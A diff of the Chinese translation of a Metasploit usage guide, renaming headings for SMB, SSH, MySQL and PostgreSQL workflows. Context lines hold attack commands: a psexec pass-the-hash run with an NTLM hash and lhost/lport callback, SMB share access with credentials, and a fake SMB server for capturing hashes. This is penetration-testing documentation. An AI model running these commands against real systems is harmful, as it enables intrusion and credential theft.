@@ -3,35 +3,35 @@
   * [概述](#概述)
     + [RHOSTS 的 URI 支持](#rhosts-的-uri-支持)
   * [HTTP 支持](#http-支持)
-    + [HTTP Examples](#http-examples)
-    + [HTTP Debugging](#http-debugging)
-    + [HTTP Credentials](#http-credentials)
-  * [SMB Support](#smb-support)
-    + [SMB Enumeration](#smb-enumeration)
-    + [SMB Server](#smb-servef)
+    + [HTTP 示例](#http-示例)
+    + [调试 HTTP](#调试-http)
+    + [HTTP 凭证](#http-凭证)
+  * [SMB 支持](#smb-支持)
+    + [SMB 枚举](#smb-枚举)
+    + [SMB 伪造服务器](#smb-伪造服务器)
     + [SMB ms17_010](#smb-ms17-010)
     + [SMB psexec](#smb-psexec)
-    + [SMB Dumping](#smb-dumping)
-    + [SMB Files](#smb-files)
-  * [SSH Workflows](#ssh-workflows)
-    + [SSH Enumeration](#ssh-enumeration)
-    + [SSH Bruteforce](#ssh-bruteforce)
-    + [SSH Login](#ssh-login)
-    + [SSH Pivoting](#ssh-pivoting)
+    + [SMB 导出哈希凭证](#smb-导出哈希凭证)
+    + [SMB 文件](#smb-文件)
+  * [SSH 支持](#ssh-支持)
+    + [SSH 枚举](#ssh-枚举)
+    + [SSH 账号爆破](#ssh-账号爆破)
+    + [SSH 登录](#ssh-登录)
+    + [SSH 隧道](#ssh-隧道)
   * [MySQL](#mysql)
-    + [MySQL Enumeration](#mysql-enumeration)
-    + [MySQL Login / Bruteforce](#mysql-login---bruteforce)
-    + [MySQL Dumping](#mysql-dumping)
-    + [MySQL Querying](#mysql-querying)
+    + [MySQL 枚举](#mysql-枚举)
+    + [MySQL 登录与爆破](#mysql-登录与爆破)
+    + [MySQL 导出信息](#mysql-导出信息)
+    + [MySQL 请求](#mysql-请求)
   * [PostgreSQL](#postgresql)
-    + [PostgreSQL Enumeration](#postgresql-enumeration)
-    + [PostgreSQL Login / Bruteforce](#postgresql-login---bruteforce)
-    + [PostgreSQL Capture Server](#postgresql-capture-server)
-    + [PostgreSQL Dumping](#postgresql-dumping)
-    + [PostgreSQL Querying](#postgresql-querying)
-    + [PostgreSQL Reverse Shell](#postgresql-reverse-shell)
-  * [Upgrading shells to Meterpreter](#upgrading-shells-to-meterpreter)
-  * [Post Modules](#post-modules)
+    + [PostgreSQL 枚举](#postgresql-枚举)
+    + [PostgreSQL 登录与爆破](#postgresql-登录与爆破)
+    + [PostgreSQL 伪造服务器](#postgresql-伪造服务器)
+    + [PostgreSQL 导出](#postgresql-导出)
+    + [PostgreSQL 查询](#postgresql-查询)
+    + [PostgreSQL 反弹 Shell](#postgresql-反弹-shell)
+  * [shell 升级为 Meterpreter](#shell-升级为-meterpreter)
+  * [Post 模块](#post-模块)
 
 ## 入门
 
@@ -255,7 +255,7 @@ run smb://192.168.123.13/share_name verbose=true store=true
 run smb://user:p4$$w0rd@192.168.123.13/share_name verbose=true store=true
 ```
 
-### SMB 服务
+### SMB 伪造服务器
 
 创建一个在返回 `NT_STATUS_LOGON_FAILURE` 之前接受凭据的模拟 SMB 服务器. 然后供后续破解这些哈希:
 
@@ -303,7 +303,7 @@ use exploit/windows/smb/psexec
 run smb://Administrator:aad3b435b51404eeaad3b435b51404ee:32693b11e6aa90eb43d32c72a07ceea6@10.10.10.161 lhost=10.10.14.13 lport=5000
 ```
 
-### SMB Dump 凭证哈希
+### SMB 导出哈希凭证
 
 导出 SAM hash 和 LSA hash:
 
